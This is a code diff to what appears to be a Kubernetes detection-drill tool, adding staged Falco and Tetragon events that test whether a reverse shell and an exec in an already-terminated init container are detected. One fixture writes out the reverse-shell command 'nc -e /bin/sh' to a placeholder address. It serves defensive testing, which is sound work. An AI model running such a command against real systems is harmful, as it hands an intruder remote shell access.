@@ -522,6 +522,55 @@ def _stage_dev_tcp(inputs: Inputs, t: Target, ts: str) -> str:
     return why
 
 
+NC_RULE = "kube-noob drill: netcat"
+INIT_NAME = "kube-noob-drill-init"
+
+
+def _stage_nc(inputs: Inputs, t: Target, ts: str) -> str:
+    """``nc -e /bin/sh`` under a Falco rule of the operator's own, at Notice (G571)."""
+    return _stage_fields(
+        inputs,
+        t,
+        ts,
+        NC_RULE,
+        {
+            "evt.type": "execve",
+            "proc.name": "nc",
+            "proc.exepath": "/usr/bin/nc",
+            "proc.tty": 0,
+            "proc.cmdline": "nc -e /bin/sh 203.0.113.5 4444",
+        },
+    )
+
+
+def _stage_init_late(inputs: Inputs, t: Target, ts: str) -> str:
+    """An exec in an init container the kubelet says had terminated a minute earlier (G572)."""
+    why = _needs_tetragon(inputs)
+    if why or inputs.sensor is None:
+        return why
+    spec = t.pod.setdefault("spec", {})
+    if not isinstance(spec, dict):
+        return "the pod spec is not an object"
+    inits = spec.setdefault("initContainers", [])
+    if isinstance(inits, list) and not any(isinstance(c, dict) and c.get("name") == INIT_NAME for c in inits):
+        inits.append({"name": INIT_NAME, "image": "example.invalid/drill:1"})
+    status = t.pod.setdefault("status", {})
+    if not isinstance(status, dict):
+        return "the pod status is not an object"
+    statuses = status.setdefault("initContainerStatuses", [])
+    when = runtime.parse_time(ts)
+    finished = (when - timedelta(seconds=60)).astimezone(UTC).strftime("%Y-%m-%dT%H:%M:%SZ")
+    if isinstance(statuses, list):
+        statuses.append({"name": INIT_NAME, "state": {"terminated": {"exitCode": 0, "finishedAt": finished}}})
+    body = _shadow_exec(t, ts)
+    process = body["process_exec"]["process"]
+    process["binary"] = "/bin/true"
+    process["arguments"] = ""
+    process["pod"]["container"]["name"] = INIT_NAME
+    inputs.sensor.append(json.dumps(body))
+    return ""
+
+
 def _workload(report: dict[str, Any], ref: str) -> dict[str, Any]:
     return next((w for w in report.get("workloads", []) if w.get("workload") == ref), {})
 
@@ -746,6 +795,24 @@ DRILLS: tuple[Drill, ...] = (
         "give Tetragon's process_exec events for the pod, with the process arguments",
         _stage_dev_tcp,
         _because("/dev/tcp"),
+    ),
+    Drill(
+        "nc-handed-shell",
+        "nc run in the pod with -e /bin/sh, under a Falco rule name of the operator's own, at Notice",
+        "G571",
+        "sensor-events",
+        "give Falco's JSON output with evt.type, proc.name, proc.cmdline and container.id",
+        _stage_nc,
+        _because("hands a shell"),
+    ),
+    Drill(
+        "init-after-exit",
+        "a process in an init container whose status says it had already terminated",
+        "G572",
+        "sensor-events",
+        "give Tetragon's process_exec events, and the Pods with status.initContainerStatuses",
+        _stage_init_late,
+        _because("finishedAt"),
     ),
 )
 
